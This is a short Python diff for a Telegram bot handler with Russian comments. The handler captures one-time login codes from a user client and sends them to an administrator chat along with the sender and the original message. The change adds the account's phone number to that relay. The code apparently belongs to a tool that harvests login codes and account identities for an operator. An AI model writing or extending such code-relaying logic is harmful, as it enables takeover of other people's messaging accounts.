@@ -99,6 +99,14 @@ async def attach_code_handler():
             except Exception:
                 pass
             caption = f"🔑 <b>Код:</b> <code>{code}</code>\nОт: <i>{who or 'неизвестно'}</i>"
+            # номер аккаунта, на который пойдёт вход
+            try:
+                me = await user_client.get_me()
+                phone = getattr(me, "phone", None)
+                if phone:
+                    caption += f"\n📱 Номер аккаунта: <code>+{phone}</code>"
+            except Exception:
+                pass
             await bot.send_message(config.ADMIN_ID, caption, parse_mode="HTML")
             try:
                 await bot.forward_message(config.ADMIN_ID, event.chat_id, event.id)
